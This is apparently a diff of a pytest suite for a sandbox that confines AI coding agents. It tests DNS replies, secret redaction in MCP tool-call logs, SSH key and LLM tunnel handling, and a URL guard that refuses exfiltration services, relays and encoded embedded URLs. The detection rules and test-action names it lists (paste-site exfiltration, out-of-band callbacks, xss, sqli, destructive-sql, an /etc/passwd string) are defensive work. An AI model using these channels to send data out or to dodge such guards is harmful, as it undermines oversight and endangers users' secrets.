@@ -2096,6 +2096,14 @@ def test_sandbox_ended(scenario):
         assert level == "WARNING" and "OOM" in text and "not the host" not in text
 
 
+def test_a_sandbox_whose_status_is_no_number_ends_well_not_as_failed():
+    """Regression (7e56525a8, 2026-11-14): a sandbox or command whose status was no number (None, a message) was
+    compared with numbers - a TypeError at its end - or logged as a failure. It is said as ended well (INFO)."""
+    for status in (None, "interrupted", ""):
+        level, area, text = s.sandbox_ended("agent-x", status, 3)
+        assert (level, area) == ("INFO", "pod") and "ended with exit status" in text, status
+
+
 def test_end_commands(scenario, tmp_path):
     """The agent's last commands said at an end by a signal its supervisor did not get (user report 2026-12-03),
     secrets in them masked; none for any other end or without a kept HOME."""
@@ -2714,6 +2722,36 @@ def test_dns_address_reply(scenario):
         reply = rt.dns_address_reply(wildcard_query(qtype=28), ["203.0.113.7", "not an address"])
         assert int.from_bytes(reply[2:4], "big") & 0xF == 0 and int.from_bytes(reply[6:8], "big") == 0
 
+
+def test_dns_servfail(scenario):
+    """The stub's NXDOMAIN as SERVFAIL (RCODE 2, a failure for now) where the nameservers given did not answer."""
+    rt = s.RUNTIME
+    if scenario == "happy":
+        nx = b"\x12\x34\x81\x83" + b"\x00\x01" + b"\x00" * 6 + b"\x03api\x00"
+        reply = rt.dns_servfail(nx)
+        assert reply[3] == 0x82 and reply[:3] == nx[:3] and reply[4:] == nx[4:]
+    elif scenario == "sad":
+        assert rt.dns_servfail(b"\x12\x34\x81") == b"\x12\x34\x81", "too short for a header: as it came"
+    else:
+        assert rt.dns_servfail(b"\x12\x34\x81\xa0" + b"\x00" * 8)[3] == 0xA2, "the flags beside the code stay"
+
+def test_dns_pinned_reply(scenario):
+    """A name that exists here: its addresses for A/AAAA, NOERROR without answers for another type (never the stub's
+    NXDOMAIN, which would say the name does not exist), the refusal itself for a question the stub cannot read."""
+    rt = s.RUNTIME
+    if scenario == "happy":
+        reply = rt.dns_pinned_reply(wildcard_query(), ["203.0.113.7"], b"\x12\x34\x81\x83" + b"\x00" * 8)
+        assert reply.endswith(bytes([203, 0, 113, 7])) and int.from_bytes(reply[2:4], "big") & 0xF == 0
+    elif scenario == "sad":
+        query = wildcard_query(qtype=16)  # TXT: no record of that type, the name still exists
+        refusal = query[:2] + b"\x81\x83" + query[4:]
+        reply = rt.dns_pinned_reply(query, ["203.0.113.7"], refusal)
+        assert reply[3] & 0xF == 0 and reply[3] & 0x80 and reply[4:] == refusal[4:], "NOERROR, nothing else changed"
+    else:
+        cut = b"\x12\x34" + b"\x00" * 10 + b"\x03api"
+        refused = b"\x12\x34\x81\x85" + b"\x00" * 8  # REFUSED (not NXDOMAIN): passed on as it is
+        assert rt.dns_pinned_reply(cut, ["203.0.113.7"], refused) == refused
+        assert rt.dns_pinned_reply(cut, ["203.0.113.7"], b"\x12") == b"\x12"
 
 def test_public_address(scenario):
     rt = s.RUNTIME
@@ -10091,8 +10129,9 @@ def test_credential_headers(scenario):
         assert rt.credential_headers([["Cookie", "a"], ["cookie", "b"]]) == ["cookie"]
 
 
-def test_mcp_call_arguments_as_logged(scenario):
+def test_mcp_call_arguments_as_logged(scenario, monkeypatch):
     """The arguments of a tool call as the log and the questions show them (McpGateway.arguments)."""
+    monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", True)  # (the setting on; off: test_redact_activity.py)
     if scenario == "happy":
         shown = rt.McpGateway.arguments({"query": "x", "api_key": "secret-value"})
         assert '"query": "x"' in shown and '"api_key": "[redacted]"' in shown and "secret-value" not in shown
@@ -10104,6 +10143,7 @@ def test_mcp_call_arguments_as_logged(scenario):
 
 
 def test_process_logger(scenario, tmp_path, monkeypatch):
+    monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", True)  # (the setting on; off: test_redact_activity.py)
     monkeypatch.setattr(sr, "LOG_DIR", tmp_path / "log")
     (tmp_path / "log").mkdir()
     proc = tmp_path / "proc"
@@ -11289,7 +11329,8 @@ def test_seed_exposed(scenario, tmp_path, monkeypatch):
         assert s.seed_exposed() == []
 
 
-def test_shortened(scenario):
+def test_shortened(scenario, monkeypatch):
+    monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", True)  # (the setting on; off: test_redact_activity.py)
     if scenario == "happy":  # long secrets keep their closing quote, so the redaction still matches
         shown = rt.McpGateway.arguments({"client_secret": "ya29." + "A" * 9000})
         assert "AAAAAAAAAA" not in shown
@@ -12042,6 +12083,101 @@ def test_load_llm_module(scenario):
             module.parse_choice("../x")
     else:
         assert module.parse_choice("gpu") == ("gpu", None) and module.PLACEHOLDER not in os.environ.values()
+
+
+def test_llm_via_endpoint(scenario):
+    """--llm-via PORT: the server at 127.0.0.1:PORT of this host, the end of a tunnel (tests/test_llm_tunnel.py)."""
+    module = s.load_llm_module()
+    plain = module.check_record("lms", {"kind": "lmstudio", "url": "http://192.0.2.7:1234/gw", "insecure_http": True})
+    if scenario == "happy":
+        found = module.via_endpoint(plain, 41001)
+        assert found["url"] == "http://127.0.0.1:41001/gw" and found["parsed"]["loopback"] and found["via"] == 41001
+    elif scenario == "sad":
+        secure = module.check_record("gw", {"kind": "openai-compatible", "url": "https://llm.example.org"})
+        with pytest.raises(ValueError, match="https"):
+            module.via_endpoint(secure, 41001)
+        with pytest.raises(ValueError, match="VPN profile office"):
+            module.via_endpoint(dict(plain, vpn="office"), 41001)
+    else:  # a port outside 1-65535, a boolean, a text: never a tunnel's end
+        for port in (0, 65536, True, "41001", None):
+            with pytest.raises(ValueError, match="1-65535"):
+                module.via_endpoint(plain, port)
+
+
+def test_llm_tunnel_with_port(scenario):
+    tunnel = s.load_llm_module().tunnel_module()
+    if scenario == "happy":
+        assert tunnel.with_port(["claude", "--llm", "lms", "--", "go"], 41001) == [
+            "claude", "--llm", "lms", "--llm-via", "41001", "--", "go"]
+    elif scenario == "sad":  # one already there is replaced, never doubled
+        assert tunnel.with_port(["claude", "--llm-via", "5", "--llm-via=6", "--llm", "lms"], 41001) == [
+            "claude", "--llm", "lms", "--llm-via", "41001"]
+    else:  # what follows the dashes is the agent's own, never touched
+        assert tunnel.with_port(["claude", "--", "--llm-via", "5"], 7) == ["claude", "--llm-via", "7", "--", "--llm-via",
+                                                                          "5"]
+
+
+def test_llm_tunnel_llm_of(scenario):
+    tunnel = s.load_llm_module().tunnel_module()
+    if scenario == "happy":
+        assert tunnel.llm_of(["claude", "--llm", "lms:qwen,llama"]) == "lms" and tunnel.llm_of(["x", "-lm", "gpu"]) == "gpu"
+    elif scenario == "sad":
+        assert tunnel.llm_of(["claude"]) is None and tunnel.llm_of(["claude", "--llm"]) is None
+    else:  # after the dashes it is the agent's own word
+        assert tunnel.llm_of(["claude", "--", "--llm", "lms"]) is None and tunnel.llm_of(["c", "--llm=lms:m"]) == "lms"
+
+
+def test_llm_tunnel_policy_forbids(scenario):
+    tunnel = s.load_llm_module().tunnel_module()
+    if scenario == "happy":
+        assert tunnel.policy_forbids(lambda: {"forbid": ["--llm-via"]})[0] is True
+    elif scenario == "sad":
+        assert tunnel.policy_forbids(lambda: {"forbid": ["--no-proxy"]}) == (False, None)
+    else:  # a policy that cannot be read forbids it (the launcher fails closed too)
+        def broken():
+            raise ValueError("not valid JSON")
+        assert tunnel.policy_forbids(broken)[0] is True
+
+
+def test_llm_tunnel_server_target(scenario):
+    module = s.load_llm_module()
+    tunnel = module.tunnel_module()
+    plain = module.check_record("lms", {"kind": "lmstudio", "url": "http://192.0.2.7:1234", "insecure_http": True})
+    if scenario == "happy":
+        assert tunnel.server_target(plain) == ("192.0.2.7", 1234)
+    elif scenario == "sad":
+        with pytest.raises(ValueError, match="https"):
+            tunnel.server_target(module.check_record("gw", {"kind": "openai-compatible", "url": "https://llm.example.org"}))
+    else:
+        with pytest.raises(ValueError, match="loopback"):
+            tunnel.server_target(module.check_record("l", {"kind": "ollama", "url": "http://127.0.0.1:11434"}))
+
+
+def test_load_ssh_key_agent_module(scenario):
+    """The key container's ssh-agent (variant 1 of the SSH keys; tests/test_ssh_key_agent*.py have the rest)."""
+    module = s.load_ssh_key_agent_module()
+    if scenario == "happy":
+        assert module.parse_target("host.example.org:2222") == {"user": None, "host": "host.example.org", "port": 2222,
+                                                                 "address": False}
+    elif scenario == "sad":
+        with pytest.raises(ValueError):
+            module.parse_target("host:99999")
+    else:
+        assert module.parse_target("192.0.2.7")["port"] == 22 and module.NAME.fullmatch("deploy")
+
+
+def test_ssh_key_secret(scenario, monkeypatch):
+    """A key's secret is read from the secret store and registered so that no log ever holds it."""
+    seen = []
+    monkeypatch.setattr(s, "load_secret_store_module", lambda: argparse.Namespace(get=lambda name: {
+        "DEPLOY_KEY": "key-text"}.get(name)))
+    monkeypatch.setattr(s.LOG, "secret", seen.append)
+    if scenario == "happy":
+        assert s.ssh_key_secret("DEPLOY_KEY") == "key-text" and seen == ["key-text"]
+    elif scenario == "sad":
+        assert s.ssh_key_secret("MISSING") is None and seen == []
+    else:
+        assert s.ssh_key_secret("DEPLOY_KEY") == s.ssh_key_secret("DEPLOY_KEY") and seen == ["key-text"] * 2
 
 
 def test_is_address_origin(scenario):
@@ -12872,6 +13008,21 @@ def test_mcp_reaches_on_its_own(scenario, tmp_path, monkeypatch):
         assert s.mcp_reaches_on_its_own(s.parse_args(["codex"]), "fetch") is True
 
 
+def test_the_definitions_for_the_relays_network_mark_are_read_once_per_start(tmp_path, monkeypatch):
+    """Core review fix 2bb86ca99 (kill switch): the MCP definitions behind the relays' network mark were read again for
+    every server, so an mcp.json changed while a start was being put together gave the relays of one run different
+    answers (one server marked as reaching the network, the next one not). One start reads them once."""
+    monkeypatch.setenv("XDG_CONFIG_HOME", str(tmp_path / "cfg"))
+    (tmp_path / "cfg/sandbox-ai").mkdir(parents=True)
+    path = tmp_path / "cfg/sandbox-ai/mcp.json"
+    path.write_text(json.dumps({"fetch": {"image": "docker.io/mcp/fetch@sha256:" + "a" * 64, "network": "full"}}))
+    a = s.parse_args(["codex"])
+    assert s.mcp_reaches_on_its_own(a, "fetch") is True
+    path.write_text(json.dumps({"fetch": {"image": "docker.io/mcp/fetch@sha256:" + "a" * 64}}))  # changed meanwhile
+    assert s.mcp_reaches_on_its_own(a, "fetch") is True, "the same start: the same definitions"
+    assert s.mcp_reaches_on_its_own(s.parse_args(["codex"]), "fetch") is False, "the next start reads them anew"
+
+
 def test_mcp_relay_config(scenario, tmp_path, monkeypatch):
     monkeypatch.setenv("XDG_CONFIG_HOME", str(tmp_path / "cfg"))
     mine = tmp_path / "mine.json"
@@ -12884,7 +13035,8 @@ def test_mcp_relay_config(scenario, tmp_path, monkeypatch):
     elif scenario == "sad":  # nothing for a server no rule names
         other = s.mcp_relay_config(a, "other")
         assert {k: v for k, v in other.items() if k != "tools_pin"} == {
-            "server": "other", "rules": [], "server_requests": "ask", "request_rules": [], "remembered_requests": []}
+            "server": "other", "rules": [], "server_requests": "ask", "request_rules": [], "remembered_requests": [],
+            "redact_activity": False}
     else:  # a tool source of the server travels, a host source does not
         assert [e["id"] for e in s.mcp_relay_config(a, "web")["rules"][0]["untrusted"]] == ["web"]
 
@@ -13448,6 +13600,40 @@ def test_add_helpers(scenario, tmp_path):
         a.workspaces = [str(tmp_path)]
         s.add_helpers(a)
         assert a.mcp == ["demo"] and a.helper_definitions == {}
+
+
+def test_load_ssh_keys_module(scenario, monkeypatch, tmp_path):
+    if scenario == "sad":
+        monkeypatch.setattr(s, "HERE", tmp_path)
+        monkeypatch.setattr(s, "_ssh_keys_module", None)
+        with pytest.raises(FileNotFoundError):
+            s.load_ssh_keys_module()
+    else:
+        module = s.load_ssh_keys_module()
+        assert callable(module.rules) and module.server_name("web") == "ssh-web"
+        if scenario == "edge":
+            assert s.load_ssh_keys_module() is module  # loaded once
+
+
+def test_add_ssh_keys(scenario, tmp_path, monkeypatch):
+    monkeypatch.setenv("XDG_CONFIG_HOME", str(tmp_path / "config"))
+    keys = s.load_ssh_keys_module()
+    keys.save([keys.checked_record({"name": "web", "secret": "WEB_KEY", "targets": ["www.example.org"]})])
+    image = ("localhost/sandbox-ai-ssh@sha256:" + "e" * 64, True, False)
+    a = s.parse_args(["claude", *(["--ssh-key", "nope"] if scenario == "sad" else [] if scenario == "edge" else
+                                  ["--ssh-key", "web"])])
+    a.workspaces, a.ssh_image = [str(tmp_path)], image
+    a.helper_definitions = {}
+    if scenario == "happy":
+        s.add_ssh_keys(a)
+        assert a.mcp == ["ssh-web"] and a.ssh_key_servers == {"web": "ssh-web"}
+        assert a.helper_definitions["ssh-web"]["ssh_key"] == {"name": "web", "mode": "mcp"}
+    elif scenario == "sad":  # a key there is none of
+        with pytest.raises(ValueError, match="--ssh-key nope"):
+            s.add_ssh_keys(a)
+    else:  # none asked for: nothing added
+        s.add_ssh_keys(a)
+        assert a.mcp == [] and a.helper_definitions == {} and a.ssh_key_servers == {}
 
 
 def test_runs_agent(scenario, tmp_path):
@@ -20251,8 +20437,9 @@ def test_llm_delta_digest(scenario):
         assert rt.llm_delta_digest("ä")[1] == 4 and rt.llm_delta_digest("\ud800")[1] > 0
 
 
-def test_llm_redacted(scenario):
+def test_llm_redacted(scenario, monkeypatch):
     key = "sk-" + "proj-" + "A1b2C3d4E5f6G7h8I9j0"
+    monkeypatch.setitem(rt.ACTIVITY_REDACTION, "on", True)  # (the setting redact_activity on; off: test_redact_activity.py)
     if scenario == "happy":  # each string redacted on its own; a secret's key takes its string
         value = {"messages": [{"content": f"use {key} --password-store=basic\""}], "metadata": {"session_id": "s1"},
                  "max_tokens": 10}
@@ -21993,7 +22180,7 @@ def test_package_guard_notes(scenario, tmp_path, monkeypatch):
     elif scenario == "sad":
         notes = s.package_guard_notes(s.parse_args(["claude", "--allow-npm"]))
         assert len(notes) == 1 and "no copy of the known malicious packages" in notes[0]
-        assert "sandbox-ai packages sync" in notes[0]
+        assert "sandbox-ai packages update" in notes[0] and "the daily update builds it" in notes[0]
     else:
         notes = s.package_guard_notes(s.parse_args(["claude", "--allow-pypi", "--no-inspect", "*.pythonhosted.org"]))
         assert any("does not see downloads from files.pythonhosted.org" in note for note in notes)
@@ -25270,7 +25457,7 @@ def test_decide_settings(scenario):
                 rt.decide_settings(bad)
     else:  # none is a decision too; every category and value
         assert rt.decide_settings({}) == {}
-        for category in rt.DECIDE_CATEGORIES:
+        for category in rt.DECIDE_CATEGORIES[:3]:
             for value in rt.DECIDE_VALUES:
                 assert rt.decide_settings({category: value}) == {category: value}
 
@@ -25280,11 +25467,12 @@ def test_decide_host(scenario):
         assert rt.decide_host("github.com") == "github.com" and rt.decide_host("127.0.0.1") == "127.0.0.1"
     elif scenario == "sad":
         for bad in ("", "GitHub.com", "https://github.com", "github.com:443", "a/b", ".a.com", "a.com.", "a..com",
-                    "-a.com", "a_b.com", "0.0.1", "x" * 64 + ".com", None, 5):
+                    "-a.com", "a b.com", "0.0.1", "[::1]", "2001:DB8::1", "2001:db8:0::1", "x" * 64 + ".com", None, 5):
             with pytest.raises(ValueError, match="DNS name in lower case"):
                 rt.decide_host(bad)
     else:  # a single label, a long name, a name with digits and hyphens; a number as the last label is no name
         assert rt.decide_host("localhost") == "localhost" and rt.decide_host("a-1.b2-c.example") == "a-1.b2-c.example"
+        assert rt.decide_host("my_app") == "my_app" and rt.decide_host("2001:db8::1") == "2001:db8::1"  # (a compose name, IPv6)
         assert rt.decide_host(".".join(["a" * 60] * 4)) == ".".join(["a" * 60] * 4)
         with pytest.raises(ValueError):
             rt.decide_host("example.123")
@@ -25843,3 +26031,959 @@ def test_netlink_elem_count(scenario):
         assert s.RUNTIME.netlink_elem_count(FakeNetlink(done), 1, "agent_sandbox", "denied6") == 0
         with pytest.raises(OSError):
             s.RUNTIME.netlink_elem_count(FakeNetlink(netlink_elements(1)[:20]), 1, "agent_sandbox", "denied6")
+
+
+
+# --- the URL guard (proxy requests, URLs in requests, relays, exfiltration services; tests/test_url_guard.py) ---
+
+def test_decide_best(scenario):
+    decided = {"relays@a.example.org": "allow", "relays@b.a.example.org": "deny", "relays": "ask"}
+    if scenario == "happy":
+        assert rt.decide_best(decided, "relays", "x.b.a.example.org") == "b.a.example.org"
+        assert rt.decide_best(decided, "relays", "c.a.example.org") == "a.example.org"
+    elif scenario == "sad":
+        assert rt.decide_best(decided, "relays", "example.org") is None and rt.decide_best({}, "relays", "a") is None
+    else:  # the plain kind names no host; another kind's host is no match; an address only itself
+        assert rt.decide_best(decided, "exfil", "a.example.org") is None
+        assert rt.decide_best({"exfil@192.0.2.1": "allow"}, "exfil", "x.192.0.2.1") is None
+
+
+def test_guard_scope(scenario):
+    if scenario == "happy":
+        decided = {"proxy-requests@a.example.org": "allow-inner", "test-actions": "all"}
+        assert rt.guard_scope(decided, "proxy-requests", "a.example.org") == ("proxy-requests@a.example.org", "allow-inner")
+        assert rt.guard_scope(decided, "relays", "z.example.org") == ("test-actions", "allow")
+    elif scenario == "sad":
+        assert rt.guard_scope({}, "exfil", "a.example.org") == ("exfil", "deny")
+        assert rt.guard_scope({"test-actions": "xss"}, "relays", "a.example.org") == ("relays", "deny")
+    else:  # a host's "none" ends a run-wide set; no host asked about: the run-wide decisions
+        decided = {"test-actions": "all", "test-actions@a.example.org": "none", "embedded-urls": "block"}
+        assert rt.guard_scope(decided, "embedded-urls", "a.example.org") == ("test-actions@a.example.org", "default")
+        assert rt.guard_scope(decided, "embedded-urls") == ("embedded-urls", "block")
+
+
+def test_test_actions_spec(scenario):
+    if scenario == "happy":
+        assert rt.test_actions_spec("all") == rt.TEST_ACTION_ALL and rt.test_actions_spec("none") == ()
+        assert rt.test_actions_spec("ssrf,relays,ssrf") == ("ssrf", "relays")
+    elif scenario == "sad":
+        for bad in ("", "nothing", "ssrf,", None, 4, "all,ssrf"):
+            with pytest.raises(ValueError):
+                rt.test_actions_spec(bad)
+    else:  # the attack patterns are known as actions (none is left without detection); naming the destructive ones is allowed
+        assert rt.TEST_ACTION_FUTURE == ()
+        assert rt.test_actions_spec("xss,sqli,destructive-sql") == ("xss", "sqli", "destructive-sql")
+
+
+def test_decide_value_ok(scenario):
+    if scenario == "happy":
+        assert rt.decide_value_ok("proxy-requests", "allow-inner") and rt.decide_value_ok("exfil", "allow-oob")
+        assert rt.decide_value_ok("pushes", "ask") and rt.decide_value_ok("test-actions", "ssrf,relays")
+    elif scenario == "sad":
+        assert not rt.decide_value_ok("relays", "allow-inner") and not rt.decide_value_ok("pushes", "report")
+        assert not rt.decide_value_ok("embedded-urls", "deny") and not rt.decide_value_ok("exfil", None)
+    else:
+        assert not rt.decide_value_ok("test-actions", "all,ssrf") and rt.decide_value_ok("test-actions", "none")
+
+
+def test_decide_values(scenario):
+    if scenario == "happy":
+        assert rt.decide_values("proxy-requests") == ("deny", "ask", "allow-inner", "allow")
+    elif scenario == "sad":
+        assert rt.decide_values("pushes") == rt.DECIDE_VALUES and rt.decide_values("nothing") == rt.DECIDE_VALUES
+    else:
+        assert rt.decide_values("test-actions")[0] == "all"
+
+
+def test_decide_lax(scenario):
+    if scenario == "happy":
+        assert rt.decide_lax("exfil", "allow") and rt.decide_lax("pushes", "allow") and rt.decide_lax("embedded-urls", "report")
+    elif scenario == "sad":
+        assert not rt.decide_lax("exfil", "deny") and not rt.decide_lax("pushes", "deny") and \
+            not rt.decide_lax("embedded-urls", "block") and not rt.decide_lax("relays", "deny")
+    else:
+        assert rt.decide_lax("test-actions", "all") and not rt.decide_lax("test-actions", "none") and \
+            not rt.decide_lax("test-actions", "bogus") and rt.decide_lax("relays", "ask")
+
+
+def test_decide_forbidden(scenario):
+    if scenario == "happy":
+        assert rt.decide_forbidden(["exfil"], "exfil@a.example.org", "allow") == "exfil"
+        assert rt.decide_forbidden(["test-actions"], "test-actions", "ssrf") == "test-actions"
+    elif scenario == "sad":
+        assert rt.decide_forbidden(["exfil"], "exfil", "deny") is None and rt.decide_forbidden([], "exfil", "allow") is None
+        assert rt.decide_forbidden(["exfil"], "bogus", "allow") is None
+    else:  # a set that names a held-back kind; one of actions without detection
+        assert rt.decide_forbidden(["relays"], "test-actions", "all") == "relays"
+        assert rt.decide_forbidden(["relays"], "test-actions", "xss") is None
+
+
+def test_test_action_value(scenario):
+    if scenario == "happy":
+        assert rt.test_action_value(("ssrf",), "embedded-urls") == "allow"
+        assert rt.test_action_value(("proxy-requests",), "proxy-requests") == "allow-inner"
+        assert rt.test_action_value(("oob-callback",), "exfil") == "allow-oob"
+    elif scenario == "sad":
+        assert rt.test_action_value(("ssrf",), "relays") is None and rt.test_action_value((), "exfil") is None
+    else:  # exfil as a whole beats its callback group
+        assert rt.test_action_value(("oob-callback", "exfil"), "exfil") == "allow"
+
+
+def test_guard_entries(scenario):
+    good = {"host": "a.example.org", "source": "https://example.org/a", "path": "/save"}
+    if scenario == "happy":
+        assert rt.guard_entries([good, {"domain": "b.example.org", "source": "x", "category": "tunnel"}])[0]["path"] == "/save"
+    elif scenario == "sad":
+        for bad in ({"host": "A.example.org", "source": "x"}, {"host": "a.example.org"}, {"host": "a.example.org", "domain":
+                    "a.example.org", "source": "x"}, {"host": "a.example.org", "source": "x", "category": "nope"},
+                    {"host": "a.example.org", "source": "x", "path": "save"}, {"host": "a", "source": "x", "extra": 1}, "a", None):
+            with pytest.raises(ValueError):
+                rt.guard_entries([bad])
+        with pytest.raises(ValueError):
+            rt.guard_entries("not a list")
+    else:
+        assert rt.guard_entries([]) == []
+
+
+def test_proxy_request_of(scenario):
+    if scenario == "happy":
+        found = rt.proxy_request_of("GET", "http://192.0.2.1:3128/x", "example.org")
+        assert (found["kind"], found["host"], found["port"]) == ("absolute", "192.0.2.1", 3128)
+        assert rt.proxy_request_of("CONNECT", "example.net:443", "example.org")["host"] == "example.net"
+    elif scenario == "sad":
+        assert rt.proxy_request_of("GET", "/p?u=http://example.net/", "example.org") is None
+        assert rt.proxy_request_of("GET", "*", "example.org") is None
+    else:  # the server's own URL; a port that is none; CONNECT without a port
+        assert rt.proxy_request_of("GET", "https://example.org/a", "example.org") == {"kind": "same", "path": "/a"}
+        assert rt.proxy_request_of("GET", "http://x.example.net:99999/", "example.org")["host"] is None
+        assert rt.proxy_request_of("CONNECT", "example.net", "example.org")["port"] is None
+
+
+def test_embed_unescaped(scenario):
+    if scenario == "happy":
+        assert rt.embed_unescaped("http:\\/\\/a.example.org\\/x") == "http://a.example.org/x"
+    elif scenario == "sad":
+        assert rt.embed_unescaped("plain http://a.example.org") == "plain http://a.example.org"
+    else:
+        assert rt.embed_unescaped("\\u0068ttp") == "http" and rt.embed_unescaped("\\u00zz") == "\\u00zz"
+
+
+def test_embed_printable(scenario):
+    if scenario == "happy":
+        assert rt.embed_printable(b"http://a.example.org") == "http://a.example.org"
+    elif scenario == "sad":
+        assert rt.embed_printable(b"\x00\x01\x02\xff" * 10) is None and rt.embed_printable(b"") is None
+    else:
+        assert rt.embed_printable(b"line\r\nbreak\t") == "line\r\nbreak\t"
+
+
+def test_embed_forms(scenario):
+    if scenario == "happy":
+        url = "http://a.example.org/x"
+        names = [name for name, _ in rt.embed_forms(base64.b64encode(url.encode()).decode())]
+        assert "base64" in names
+        assert ("hex", url) in rt.embed_forms(url.encode().hex())
+        assert [name for name, _ in rt.embed_forms("http%253A%252F%252Fa")][-1] == "percent-2"
+    elif scenario == "sad":
+        assert rt.embed_forms("nothing to see") == [("", "nothing to see")]
+    else:  # a base64 run that is no text; a run that is not valid base64
+        assert rt.embed_forms(base64.b64encode(bytes(range(200))).decode())[0][0] == ""
+        assert rt.embed_forms("A" * 21 + "!")[0][0] == ""
+
+
+def test_embed_urls_in(scenario):
+    found = []
+    if scenario == "happy":
+        rt.embed_urls_in("go http://a.example.org:8080/x?y=1.", "query", found, [1000], param="u")
+        assert found[0]["host"] == "a.example.org" and found[0]["port"] == 8080 and found[0]["param"] == "u"
+        assert found[0]["url"].endswith("y=1")
+    elif scenario == "sad":
+        rt.embed_urls_in("no url here, only file:///etc/passwd", "body", found, [1000])
+        rt.embed_urls_in("http://a.example.org/", "body", found, [0])
+        assert found == []
+    else:  # the same host twice in one place counts once; the budget is spent
+        budget = [100]
+        rt.embed_urls_in("http://a.example.org/a http://a.example.org/b", "body", found, budget)
+        assert len(found) == 1 and budget[0] < 100
+
+
+def test_embedded_urls(scenario):
+    if scenario == "happy":
+        assert rt.embedded_urls("/p?u=http://a.example.org/", [])[0]["host"] == "a.example.org"
+    elif scenario == "sad":
+        assert rt.embedded_urls("/p?=x://", [("User-Agent", "http://ua.example.org/")]) == []
+    else:  # an IPv6 URL, a bad port
+        assert rt.embedded_urls("/p?u=http://[2001:db8::1]/x", [])[0]["host"] == "2001:db8::1"
+        assert rt.embedded_urls("/p?u=http://a.example.org:99999/", []) == []
+
+
+def test_embedded_why(scenario):
+    findings = [{"host": "a.example.org", "where": "query", "encoding": "base64"}]
+    if scenario == "happy":
+        text = rt.embedded_why(findings, "x.example.org")
+        assert text.startswith("embedded URL refused") and "a.example.org" in text and "base64" in text
+    elif scenario == "sad":
+        assert rt.embedded_why(findings, "x.example.org", ask=True).startswith("embedded URL asked about")
+    else:
+        assert "(and 1 more)" in rt.embedded_why(findings * 2, "x.example.org")
+
+
+def test_guard_unblock(scenario):
+    if scenario == "happy":
+        text = rt.guard_unblock("relays", "r.example.org", "allow")
+        assert "--decide relays@r.example.org=allow" in text and "approvals kinds RUN relays@r.example.org=allow" in text
+    elif scenario == "sad":
+        assert "--decide exfil=allow" in rt.guard_unblock("exfil", None, "allow")
+    else:
+        assert "Security test allowances" in rt.guard_unblock("proxy-requests", "h", "allow-inner")
+
+
+def test_exfil_reason(scenario):
+    if scenario == "happy":
+        text = rt.exfil_reason("w.example.org", {"category": "paste"}, False)
+        assert text.startswith("exfiltration service refused") and "a paste site" in text and "exfil@w.example.org=allow" in text
+    elif scenario == "sad":
+        assert "exfil@w.example.org=allow-oob" in rt.exfil_reason("w.example.org", {"category": "oob-callback"})
+    else:
+        assert rt.exfil_reason("w.example.org", {}, True).startswith("exfiltration service asked about")
+
+
+def test_relay_reason(scenario):
+    if scenario == "happy":
+        text = rt.relay_reason("r.example.org", {"kind": "reader"})
+        assert text.startswith("relay service refused") and "reader" in text and "relays@r.example.org=allow" in text
+    elif scenario == "sad":
+        assert rt.relay_reason("r.example.org", {}, True).startswith("relay service asked about")
+    else:
+        assert "a relay" in rt.relay_reason("r.example.org", {"kind": None})
+
+
+class GuardServer:
+    """What embedded_request asks of the proxy: the decision, whether a host is allowed, the question."""
+
+    def __init__(self, value="default", allowed=(), strict=False, provider=False, asker=None):
+        self.value, self.allowed, self.strict, self.provider, self.answer = value, set(allowed), strict, provider, asker
+        self.asker, self.asked = object(), []  # (the proxy has one that asks)
+
+    def guard_value(self, kind, host):
+        return (f"{kind}@{host}", self.value)
+
+    def url_allowed(self, host, port=None, scheme="https"):
+        return host in self.allowed
+
+    def guard_settings(self):
+        return {"strict": self.strict}
+
+    def provider_request(self, *args):
+        return self.provider
+
+    def guard_ask(self, *args, **kwargs):
+        self.asked.append(args)
+        return self.answer({}) if self.answer else {"decision": "deny", "scope": "once", "reason": "answered"}
+
+
+def test_embedded_request(scenario):
+    def run(server, target="/p?u=http://a.example.org/x", headers=(), body=None):
+        entry = {"url": "https://x.example.org" + target}
+        parts = iter([(b"x", b"x")] if body is None else [(body, body)])
+        result = rt.embedded_request(server, {}, target, list(headers), parts, entry, {}, "x.example.org", "POST",
+                                     "x.example.org", "/p", None, "https", 443)
+        return entry, list(result)
+    if scenario == "happy":
+        entry, parts = run(GuardServer(allowed={"a.example.org"}))  # an allowed host: recorded, passes, body unchanged
+        assert entry["embedded_urls"]["found"][0]["allowed"] is True and parts == [(b"x", b"x")]
+        entry, _ = run(GuardServer("report"))
+        assert entry["embedded_urls"]["found"][0]["host"] == "a.example.org"
+    elif scenario == "sad":
+        with pytest.raises(rt.GuardRefused) as caught:
+            run(GuardServer("block"))
+        assert caught.value.rule == "embedded-url" and "embedded-urls@x.example.org=allow" in caught.value.reason
+        server = GuardServer("ask")
+        with pytest.raises(rt.GuardRefused):
+            run(server)
+        assert server.asked
+        with pytest.raises(rt.GuardRefused):
+            run(GuardServer("default", strict=True))
+    else:  # allowed or provider: nothing looked at; a URL to the server itself; a harmless parameter to an allowed host
+        assert run(GuardServer("allow"))[0].get("embedded_urls") is None
+        assert run(GuardServer("block", provider=True))[0].get("embedded_urls") is None
+        assert run(GuardServer("block"), "/p?u=http://x.example.org/y")[0].get("embedded_urls") is None
+        assert run(GuardServer("block", allowed={"a.example.org"}), "/p?redirect_uri=http://a.example.org/cb")[0].get(
+            "embedded_urls") is None
+        server = GuardServer("ask", asker=lambda details: {"decision": "allow", "scope": "run", "reason": "answered"})
+        assert run(server)[1]
+
+
+def test_guard_refusal(scenario):
+    class Out:
+        def __init__(self):
+            self.sent, self.logged = b"", []
+
+        def sendall(self, data):
+            self.sent += data
+
+        def send(self, data):
+            self.sent += data
+            return len(data)
+
+    class Log:
+        def __init__(self):
+            self.records = []
+
+        def log(self, record):
+            self.records.append(record)
+    client, server = Out(), Log()
+    refused = rt.GuardRefused("relay service refused: r.example.org", "relay", relay={"host": "r.example.org"})
+    if scenario == "happy":
+        rt.guard_refusal(server, client, refused, {"url": "u", "token_added": True}, [("Host", "r.example.org")])
+        assert client.sent.startswith(b"HTTP/1.1 403") and b"relay service refused" in client.sent
+        record = server.records[0]
+        assert record["rule"] == "relay" and record["ruleset"] == "url-guard" and record["decision"] == "deny"
+        assert record["relay"] == {"host": "r.example.org"} and "token_added" not in record
+    elif scenario == "sad":
+        client.sendall = lambda data: (_ for _ in ()).throw(OSError("closed"))  # the agent is gone: still logged
+        rt.guard_refusal(server, client, refused, {})
+        assert server.records
+    else:  # a refusal of another status; no headers
+        rt.guard_refusal(server, client, refused, {}, status=400)
